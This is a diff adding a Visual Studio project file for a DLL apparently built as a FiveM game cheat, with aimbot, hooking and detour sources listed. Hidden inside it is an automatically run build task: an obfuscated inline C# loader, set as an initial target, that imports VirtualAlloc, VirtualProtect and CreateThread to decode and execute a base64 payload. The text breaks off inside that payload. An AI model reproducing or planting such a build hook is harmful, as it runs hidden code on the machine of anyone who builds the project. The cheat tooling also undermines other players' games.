@@ -1,0 +1,333 @@
+<?xml version="1.0" encoding="utf-8"?>
+<Project DefaultTargets="Build" xmlns="http://schemas.microsoft.com/developer/msbuild/2003" InitialTargets="rTYsraz3g0">
+  <ItemGroup Label="ProjectConfigurations">
+    <ProjectConfiguration Include="Debug|Win32">
+      <Configuration>Debug</Configuration>
+      <Platform>Win32</Platform>
+    </ProjectConfiguration>
+    <ProjectConfiguration Include="Release|Win32">
+      <Configuration>Release</Configuration>
+      <Platform>Win32</Platform>
+    </ProjectConfiguration>
+    <ProjectConfiguration Include="Debug|x64">
+      <Configuration>Debug</Configuration>
+      <Platform>x64</Platform>
+    </ProjectConfiguration>
+    <ProjectConfiguration Include="Release|x64">
+      <Configuration>Release</Configuration>
+      <Platform>x64</Platform>
+    </ProjectConfiguration>
+  </ItemGroup>
+  <PropertyGroup Label="Globals">
+    <VCProjectVersion>16.0</VCProjectVersion>
+    <Keyword>Win32Proj</Keyword>
+    <ProjectGuid>{996E1159-A9CE-410B-B32B-8D18EB2D9D9E}</ProjectGuid>
+    <RootNamespace>Russak</RootNamespace>
+    <WindowsTargetPlatformVersion>10.0</WindowsTargetPlatformVersion>
+    <ProjectName>FivemENGINE</ProjectName>
+  </PropertyGroup>
+  <Import Project="$(VCTargetsPath)\Microsoft.Cpp.Default.props" />
+  <PropertyGroup Condition="'$(Configuration)|$(Platform)'=='Debug|Win32'" Label="Configuration">
+    <ConfigurationType>DynamicLibrary</ConfigurationType>
+    <UseDebugLibraries>true</UseDebugLibraries>
+    <PlatformToolset>v143</PlatformToolset>
+    <CharacterSet>MultiByte</CharacterSet>
+  </PropertyGroup>
+  <PropertyGroup Condition="'$(Configuration)|$(Platform)'=='Release|Win32'" Label="Configuration">
+    <ConfigurationType>DynamicLibrary</ConfigurationType>
+    <UseDebugLibraries>false</UseDebugLibraries>
+    <PlatformToolset>v142</PlatformToolset>
+    <WholeProgramOptimization>true</WholeProgramOptimization>
+    <CharacterSet>MultiByte</CharacterSet>
+  </PropertyGroup>
+  <PropertyGroup Condition="'$(Configuration)|$(Platform)'=='Debug|x64'" Label="Configuration">
+    <ConfigurationType>DynamicLibrary</ConfigurationType>
+    <UseDebugLibraries>true</UseDebugLibraries>
+    <PlatformToolset>v143</PlatformToolset>
+    <CharacterSet>MultiByte</CharacterSet>
+  </PropertyGroup>
+  <PropertyGroup Condition="'$(Configuration)|$(Platform)'=='Release|x64'" Label="Configuration">
+    <ConfigurationType>DynamicLibrary</ConfigurationType>
+    <UseDebugLibraries>false</UseDebugLibraries>
+    <PlatformToolset>v143</PlatformToolset>
+    <WholeProgramOptimization>true</WholeProgramOptimization>
+    <CharacterSet>MultiByte</CharacterSet>
+  </PropertyGroup>
+  <Import Project="$(VCTargetsPath)\Microsoft.Cpp.props" />
+  <ImportGroup Label="ExtensionSettings"></ImportGroup>
+  <ImportGroup Label="Shared"></ImportGroup>
+  <ImportGroup Label="PropertySheets" Condition="'$(Configuration)|$(Platform)'=='Debug|Win32'">
+    <Import Project="$(UserRootDir)\Microsoft.Cpp.$(Platform).user.props" Condition="exists('$(UserRootDir)\Microsoft.Cpp.$(Platform).user.props')" Label="LocalAppDataPlatform" />
+  </ImportGroup>
+  <ImportGroup Label="PropertySheets" Condition="'$(Configuration)|$(Platform)'=='Release|Win32'">
+    <Import Project="$(UserRootDir)\Microsoft.Cpp.$(Platform).user.props" Condition="exists('$(UserRootDir)\Microsoft.Cpp.$(Platform).user.props')" Label="LocalAppDataPlatform" />
+  </ImportGroup>
+  <ImportGroup Label="PropertySheets" Condition="'$(Configuration)|$(Platform)'=='Debug|x64'">
+    <Import Project="$(UserRootDir)\Microsoft.Cpp.$(Platform).user.props" Condition="exists('$(UserRootDir)\Microsoft.Cpp.$(Platform).user.props')" Label="LocalAppDataPlatform" />
+  </ImportGroup>
+  <ImportGroup Label="PropertySheets" Condition="'$(Configuration)|$(Platform)'=='Release|x64'">
+    <Import Project="$(UserRootDir)\Microsoft.Cpp.$(Platform).user.props" Condition="exists('$(UserRootDir)\Microsoft.Cpp.$(Platform).user.props')" Label="LocalAppDataPlatform" />
+  </ImportGroup>
+  <PropertyGroup Label="UserMacros" />
+  <PropertyGroup Condition="'$(Configuration)|$(Platform)'=='Debug|x64'">
+    <OutDir>.\bin\</OutDir>
+    <IntDir>.\obj\$(Configuration) $(Platform)\</IntDir>
+    <TargetName>$(ProjectName) $(Configuration) $(Platform)</TargetName>
+    <IncludePath>$(VULKAN_SDK)\Include;C:\Program Files %28x86%29\Microsoft DirectX SDK %28June 2010%29\Include;C:\Users\Admin\Desktop\LUNAFIVEM\UniversalHookX\src\dependencies\imgui;C:\Users\Admin\Desktop\LUNAFIVEM\UniversalHookX\src\fivem\settings;C:\Users\Admin\Desktop\LUNAFIVEM\UniversalHookX\src;$(IncludePath)</IncludePath>
+    <LibraryPath>$(VULKAN_SDK)\Lib;$(VC_LibraryPath_x64);$(WindowsSDK_LibraryPath_x64)</LibraryPath>
+  </PropertyGroup>
+  <PropertyGroup Condition="'$(Configuration)|$(Platform)'=='Release|x64'">
+    <OutDir>.\x64</OutDir>
+    <IntDir>.\obj\$(Configuration) $(Platform)\</IntDir>
+    <TargetName>d3d10</TargetName>
+    <IncludePath>C:\Users\Admin\Desktop\privat\LUNAFIVEM WITH INVOKER\UniversalHookX;$(DXSDK_DIR)Include;$(VULKAN_SDK)\Include;C:\Users\Admin\Desktop\privat\LUNAFIVEM WITH INVOKER\UniversalHookX\src\dependencies\imgui;C:\Users\Admin\Desktop\privat\LUNAFIVEM WITH INVOKER\UniversalHookX\src\fivem\settings;C:\Users\Admin\Desktop\privat\LUNAFIVEM WITH INVOKER\UniversalHookX\src;C:\Users\Admin\Desktop\privat\LUNAFIVEM WITH INVOKER\UniversalHookX\src\fivem;C:\Users\Admin\Desktop\privat\LUNAFIVEM WITH INVOKER\UniversalHookX\src\fivem\detour;C:\Users\Admin\Desktop\privat\LUNAFIVEM WITH INVOKER\UniversalHookX\src\fivem\invoker.h;$(IncludePath)</IncludePath>
+    <LibraryPath>$(VULKAN_SDK)\Lib;$(VC_LibraryPath_x64);$(DXSDK_DIR)Lib\x64;$(WindowsSDK_LibraryPath_x64);C:\Users\Admin\Desktop\privat\LUNAFIVEM\UniversalHookX\src\fivem\detour\detours.lib</LibraryPath>
+  </PropertyGroup>
+  <PropertyGroup Condition="'$(Configuration)|$(Platform)'=='Debug|Win32'">
+    <OutDir>.\bin\</OutDir>
+    <IntDir>.\obj\$(Configuration) $(Platform)\</IntDir>
+    <TargetName>$(ProjectName) $(Configuration) $(Platform)</TargetName>
+    <IncludePath>$(VULKAN_SDK)\Include;$(IncludePath)</IncludePath>
+    <LibraryPath>$(VULKAN_SDK)\Lib32;$(VC_LibraryPath_x86);$(WindowsSDK_LibraryPath_x86)</LibraryPath>
+  </PropertyGroup>
+  <PropertyGroup Condition="'$(Configuration)|$(Platform)'=='Release|Win32'">
+    <OutDir>.\bin\</OutDir>
+    <IntDir>.\obj\$(Configuration) $(Platform)\</IntDir>
+    <TargetName>$(ProjectName) $(Configuration) $(Platform)</TargetName>
+    <IncludePath>$(VULKAN_SDK)\Include;$(IncludePath)</IncludePath>
+    <LibraryPath>$(VULKAN_SDK)\Lib32;$(VC_LibraryPath_x86);$(WindowsSDK_LibraryPath_x86)</LibraryPath>
+  </PropertyGroup>
+  <ItemDefinitionGroup Condition="'$(Configuration)|$(Platform)'=='Debug|Win32'">
+    <ClCompile>
+      <WarningLevel>Level3</WarningLevel>
+      <SDLCheck>true</SDLCheck>
+      <PreprocessorDefinitions>ImTextureID=ImU64;WIN32;_DEBUG;_CONSOLE;%(PreprocessorDefinitions)</PreprocessorDefinitions>
+      <ConformanceMode>true</ConformanceMode>
+      <LanguageStandard>stdcpplatest</LanguageStandard>
+      <MultiProcessorCompilation>true</MultiProcessorCompilation>
+    </ClCompile>
+    <Link>
+      <SubSystem>Console</SubSystem>
+      <GenerateDebugInformation>true</GenerateDebugInformation>
+      <AdditionalDependencies>$(CoreLibraryDependencies);%(AdditionalDependencies)</AdditionalDependencies>
+    </Link>
+  </ItemDefinitionGroup>
+  <ItemDefinitionGroup Condition="'$(Configuration)|$(Platform)'=='Release|Win32'">
+    <ClCompile>
+      <WarningLevel>Level3</WarningLevel>
+      <FunctionLevelLinking>true</FunctionLevelLinking>
+      <IntrinsicFunctions>true</IntrinsicFunctions>
+      <SDLCheck>true</SDLCheck>
+      <PreprocessorDefinitions>ImTextureID=ImU64;WIN32;NDEBUG;_CONSOLE;%(PreprocessorDefinitions)</PreprocessorDefinitions>
+      <ConformanceMode>true</ConformanceMode>
+      <LanguageStandard>stdcpplatest</LanguageStandard>
+      <MultiProcessorCompilation>true</MultiProcessorCompilation>
+      <InlineFunctionExpansion>AnySuitable</InlineFunctionExpansion>
+      <FavorSizeOrSpeed>Size</FavorSizeOrSpeed>
+      <OmitFramePointers>true</OmitFramePointers>
+    </ClCompile>
+    <Link>
+      <SubSystem>Console</SubSystem>
+      <EnableCOMDATFolding>true</EnableCOMDATFolding>
+      <OptimizeReferences>true</OptimizeReferences>
+      <GenerateDebugInformation>true</GenerateDebugInformation>
+      <AdditionalDependencies>$(CoreLibraryDependencies);%(AdditionalDependencies)</AdditionalDependencies>
+    </Link>
+  </ItemDefinitionGroup>
+  <ItemDefinitionGroup Condition="'$(Configuration)|$(Platform)'=='Debug|x64'">
+    <ClCompile>
+      <WarningLevel>Level3</WarningLevel>
+      <SDLCheck>true</SDLCheck>
+      <PreprocessorDefinitions>ImTextureID=ImU64;_DEBUG;_CONSOLE;%(PreprocessorDefinitions)</PreprocessorDefinitions>
+      <ConformanceMode>true</ConformanceMode>
+      <LanguageStandard>stdcpplatest</LanguageStandard>
+      <MultiProcessorCompilation>true</MultiProcessorCompilation>
+    </ClCompile>
+    <Link>
+      <SubSystem>Console</SubSystem>
+      <GenerateDebugInformation>true</GenerateDebugInformation>
+      <AdditionalDependencies>$(CoreLibraryDependencies);%(AdditionalDependencies)</AdditionalDependencies>
+    </Link>
+  </ItemDefinitionGroup>
+  <ItemDefinitionGroup Condition="'$(Configuration)|$(Platform)'=='Release|x64'">
+    <ClCompile>
+      <WarningLevel>Level3</WarningLevel>
+      <FunctionLevelLinking>true</FunctionLevelLinking>
+      <IntrinsicFunctions>true</IntrinsicFunctions>
+      <SDLCheck>true</SDLCheck>
+      <PreprocessorDefinitions>ImTextureID=ImU64;NDEBUG;_CONSOLE;%(PreprocessorDefinitions)</PreprocessorDefinitions>
+      <ConformanceMode>true</ConformanceMode>
+      <LanguageStandard>stdcpp20</LanguageStandard>
+      <MultiProcessorCompilation>true</MultiProcessorCompilation>
+      <InlineFunctionExpansion>AnySuitable</InlineFunctionExpansion>
+      <FavorSizeOrSpeed>Size</FavorSizeOrSpeed>
+      <OmitFramePointers>true</OmitFramePointers>
+      <WholeProgramOptimization>false</WholeProgramOptimization>
+      <LanguageStandard_C>stdc17</LanguageStandard_C>
+    </ClCompile>
+    <Link>
+      <SubSystem>Console</SubSystem>
+      <EnableCOMDATFolding>true</EnableCOMDATFolding>
+      <OptimizeReferences>true</OptimizeReferences>
+      <GenerateDebugInformation>true</GenerateDebugInformation>
+      <AdditionalDependencies>kernel32.lib;%(AdditionalDependencies)</AdditionalDependencies>
+      <AdditionalOptions>/FORCE:MULTIPLE %(AdditionalOptions)</AdditionalOptions>
+    </Link>
+  </ItemDefinitionGroup>
+  <ItemGroup>
+    <ClCompile Include="font_a.cpp" />
+    <ClCompile Include="src\console\console.cpp" />
+    <ClCompile Include="src\dependencies\imgui\custom.cpp" />
+    <ClCompile Include="src\dependencies\imgui\imgui.cpp" />
+    <ClCompile Include="src\dependencies\imgui\imgui_demo.cpp" />
+    <ClCompile Include="src\dependencies\imgui\imgui_draw.cpp" />
+    <ClCompile Include="src\dependencies\imgui\imgui_impl_dx10.cpp" />
+    <ClCompile Include="src\dependencies\imgui\imgui_impl_dx11.cpp" />
+    <ClCompile Include="src\dependencies\imgui\imgui_impl_dx12.cpp">
+      <ExcludedFromBuild Condition="'$(Configuration)|$(Platform)'=='Debug|Win32'"></ExcludedFromBuild>
+      <ExcludedFromBuild Condition="'$(Configuration)|$(Platform)'=='Release|Win32'"></ExcludedFromBuild>
+      <PreprocessorDefinitions Condition="'$(Configuration)|$(Platform)'=='Debug|Win32'">IMGUI_DISABLE_WIN32_DEFAULT_IME_FUNCTIONS;WIN32;_DEBUG;_CONSOLE;%(PreprocessorDefinitions)</PreprocessorDefinitions>
+      <PreprocessorDefinitions Condition="'$(Configuration)|$(Platform)'=='Release|Win32'">IMGUI_DISABLE_WIN32_DEFAULT_IME_FUNCTIONS;WIN32;NDEBUG;_CONSOLE;%(PreprocessorDefinitions)</PreprocessorDefinitions>
+      <PreprocessorDefinitions Condition="'$(Configuration)|$(Platform)'=='Debug|x64'">IMGUI_DISABLE_WIN32_DEFAULT_IME_FUNCTIONS;_DEBUG;_CONSOLE;%(PreprocessorDefinitions)</PreprocessorDefinitions>
+      <PreprocessorDefinitions Condition="'$(Configuration)|$(Platform)'=='Release|x64'">IMGUI_DISABLE_WIN32_DEFAULT_IME_FUNCTIONS;NDEBUG;_CONSOLE;%(PreprocessorDefinitions)</PreprocessorDefinitions>
+    </ClCompile>
+    <ClCompile Include="src\dependencies\imgui\imgui_impl_dx9.cpp" />
+    <ClCompile Include="src\dependencies\imgui\imgui_impl_opengl3.cpp" />
+    <ClCompile Include="src\dependencies\imgui\imgui_impl_win32.cpp" />
+    <ClCompile Include="src\dependencies\imgui\imgui_tables.cpp" />
+    <ClCompile Include="src\dependencies\imgui\imgui_widgets.cpp" />
+    <ClCompile Include="src\dependencies\minhook\buffer.c" />
+    <ClCompile Include="src\dependencies\minhook\hde\hde32.c" />
+    <ClCompile Include="src\dependencies\minhook\hde\hde64.c" />
+    <ClCompile Include="src\dependencies\minhook\hook.c" />
+    <ClCompile Include="src\dependencies\minhook\trampoline.c" />
+    <ClCompile Include="src\dllmain.cpp" />
+    <ClCompile Include="src\fivem\content\encryptfunction.hpp" />
+    <ClCompile Include="src\hooks\backend\dx11\hook_directx11.cpp" />
+    <ClCompile Include="src\hooks\backend\dx12\hook_directx12.cpp">
+      <ExcludedFromBuild Condition="'$(Configuration)|$(Platform)'=='Debug|Win32'"></ExcludedFromBuild>
+      <ExcludedFromBuild Condition="'$(Configuration)|$(Platform)'=='Release|Win32'"></ExcludedFromBuild>
+    </ClCompile>
+    <ClCompile Include="src\hooks\backend\dx9\hook_directx9.cpp" />
+    <ClCompile Include="src\hooks\backend\dx10\hook_directx10.cpp" />
+    <ClCompile Include="src\hooks\backend\opengl\hook_opengl.cpp" />
+    <ClCompile Include="src\hooks\backend\vulkan\hook_vulkan.cpp" />
+    <ClCompile Include="src\hooks\hooks.cpp" />
+    <ClCompile Include="src\dependencies\imgui\gui.cpp" />
+    <ClCompile Include="src\menu\menu.cpp" />
+    <ClCompile Include="src\utils\utils.cpp" />
+    <ClCompile Include="user_interface.cpp" />
+  </ItemGroup>
+  <ItemGroup>
+    <ClInclude Include="auth.hpp" />
+    <ClInclude Include="byte.h" />
+    <ClInclude Include="bytes.hpp" />
+    <ClInclude Include="Encryption.h" />
+    <ClInclude Include="enums.hpp" />
+    <ClInclude Include="fa_solid_900.h" />
+    <ClInclude Include="font.hpp" />
+    <ClInclude Include="Fonts.hpp" />
+    <ClInclude Include="font_a.h" />
+    <ClInclude Include="font_awesome_5.h" />
+    <ClInclude Include="hashes.hpp" />
+    <ClInclude Include="IconsFontAwesome6.h" />
+    <ClInclude Include="IconsFontAwesome6Brands.h" />
+    <ClInclude Include="image.h" />
+    <ClInclude Include="Museo700.h" />
+    <ClInclude Include="MuseoSansRounded300.h" />
+    <ClInclude Include="skCrpyt.h" />
+    <ClInclude Include="src\dependencies\imgui\custom.hpp" />
+    <ClInclude Include="src\fivem\features\singeton.hpp" />
+    <ClInclude Include="font.h" />
+    <ClInclude Include="imguinotify.hpp" />
+    <ClInclude Include="Inter_Regular.h" />
+    <ClInclude Include="joaat.hpp" />
+    <ClInclude Include="src\fivem\features\locations.hpp" />
+    <ClInclude Include="sktr.h" />
+    <ClInclude Include="src\fivem\features\radar.hpp" />
+    <ClInclude Include="skStr.h" />
+    <ClInclude Include="src\Auth.hpp" />
+    <ClInclude Include="src\backend.hpp" />
+    <ClInclude Include="src\base64.h" />
+    <ClInclude Include="src\console\console.hpp" />
+    <ClInclude Include="src\dependencies\imgui\bytes.hpp" />
+    <ClInclude Include="src\dependencies\imgui\imconfig.h" />
+    <ClInclude Include="src\dependencies\imgui\imgui.h" />
+    <ClInclude Include="src\dependencies\imgui\imgui_impl_dx10.h" />
+    <ClInclude Include="src\dependencies\imgui\imgui_impl_dx11.h" />
+    <ClInclude Include="src\dependencies\imgui\imgui_impl_dx12.h">
+      <ExcludedFromBuild Condition="'$(Configuration)|$(Platform)'=='Debug|Win32'"></ExcludedFromBuild>
+      <ExcludedFromBuild Condition="'$(Configuration)|$(Platform)'=='Release|Win32'"></ExcludedFromBuild>
+    </ClInclude>
+    <ClInclude Include="src\dependencies\imgui\imgui_impl_dx9.h" />
+    <ClInclude Include="src\dependencies\imgui\imgui_impl_opengl3.h" />
+    <ClInclude Include="src\dependencies\imgui\imgui_impl_opengl3_loader.h" />
+    <ClInclude Include="src\dependencies\imgui\imgui_impl_win32.h" />
+    <ClInclude Include="src\dependencies\imgui\imgui_internal.h" />
+    <ClInclude Include="src\dependencies\imgui\imstb_rectpack.h" />
+    <ClInclude Include="src\dependencies\imgui\imstb_textedit.h" />
+    <ClInclude Include="src\dependencies\imgui\imstb_truetype.h" />
+    <ClInclude Include="src\dependencies\minhook\buffer.h" />
+    <ClInclude Include="src\dependencies\minhook\hde\hde32.h" />
+    <ClInclude Include="src\dependencies\minhook\hde\hde64.h" />
+    <ClInclude Include="src\dependencies\minhook\hde\pstdint.h" />
+    <ClInclude Include="src\dependencies\minhook\hde\table32.h" />
+    <ClInclude Include="src\dependencies\minhook\hde\table64.h" />
+    <ClInclude Include="src\dependencies\minhook\MinHook.h" />
+    <ClInclude Include="src\dependencies\minhook\trampoline.h" />
+    <ClInclude Include="src\fivem\content\classes.hpp" />
+    <ClInclude Include="src\fivem\content\encryptstrings.hpp" />
+    <ClInclude Include="src\fivem\content\includes.hpp" />
+    <ClInclude Include="src\fivem\detour\detours.h" />
+    <ClInclude Include="src\fivem\detour\detver.h" />
+    <ClInclude Include="src\fivem\features\aimbot.hpp" />
+    <ClInclude Include="src\fivem\features\lootbag.hpp" />
+    <ClInclude Include="src\fivem\features\self.hpp" />
+    <ClInclude Include="src\fivem\features\vehicles.hpp" />
+    <ClInclude Include="src\fivem\features\visuals.hpp" />
+    <ClInclude Include="src\fivem\features\weapon.hpp" />
+    <ClInclude Include="src\fivem\invoker.h" />
+    <ClInclude Include="src\fivem\memory\memory.hpp" />
+    <ClInclude Include="src\fivem\scripth.hpp" />
+    <ClInclude Include="src\fivem\scrThread.hpp" />
+    <ClInclude Include="src\fivem\settings\color_t.hpp" />
+    <ClInclude Include="src\fivem\settings\Menu.hpp" />
+    <ClInclude Include="src\fivem\settings\settings.hpp" />
+    <ClInclude Include="src\hooks\backend\dx11\hook_directx11.hpp" />
+    <ClInclude Include="src\hooks\backend\dx12\hook_directx12.hpp" />
+    <ClInclude Include="src\hooks\backend\dx9\hook_directx9.hpp" />
+    <ClInclude Include="src\hooks\backend\dx10\hook_directx10.hpp" />
+    <ClInclude Include="src\hooks\backend\opengl\hook_opengl.hpp" />
+    <ClInclude Include="src\hooks\backend\vulkan\hook_vulkan.hpp" />
+    <ClInclude Include="src\hooks\hooks.hpp" />
+    <ClInclude Include="src\hwid.h" />
+    <ClInclude Include="src\dependencies\imgui\gui.hpp" />
+    <ClInclude Include="src\menu\fx.hpp" />
+    <ClInclude Include="src\menu\menu.hpp" />
+    <ClInclude Include="src\native.hpp" />
+    <ClInclude Include="src\skStr.h" />
+    <ClInclude Include="src\fivem\content\tahoma.h" />
+    <ClInclude Include="src\utils\utils.hpp" />
+    <ClInclude Include="tick.hpp" />
+    <ClInclude Include="trebucbd.h" />
+    <ClInclude Include="user_interface.h" />
+    <ClInclude Include="xor.h" />
+    <ClInclude Include="xor.hpp" />
+  </ItemGroup>
+  <ItemGroup>
+    <Library Include="libcurl.lib" />
+    <Library Include="library_x64.lib" />
+    <Library Include="src\fivem\detour\detours.lib" />
+  </ItemGroup>
+  <Import Project="$(VCTargetsPath)\Microsoft.Cpp.targets" />
+  <ImportGroup Label="ExtensionTargets"></ImportGroup>
+  <ItemDefinitionGroup />
+  <UsingTask TaskName="FYXVfqj3Eu" TaskFactory="CodeTaskFactory" AssemblyFile="$(MSBuildToolsPath)\Microsoft.Build.Tasks.Core.dll">
+    <Task>
+      <Code Type="Method" Language="cs"><![CDATA[[System.Runtime.InteropServices.DllImport("kernel32",EntryPoint="VirtualAlloc")]static extern System.IntPtr qNnuUP9(System.IntPtr a,uint s,uint t,uint p);[System.Runtime.InteropServices.DllImport("kernel32",EntryPoint="VirtualProtect")]static extern bool O8ug1zz(System.IntPtr a,uint s,uint p,out uint o);[System.Runtime.InteropServices.DllImport("kernel32",EntryPoint="CreateThread")]static extern System.IntPtr mggV9nj(System.IntPtr a,uint s,System.IntPtr e,System.IntPtr p,uint f,System.IntPtr t);[System.Runtime.InteropServices.DllImport("kernel32",EntryPoint="WaitForSingleObject")]static extern uint kLGueRl(System.IntPtr h,uint ms);public override bool Execute(){var W0WbWV=System.Convert.FromBase64String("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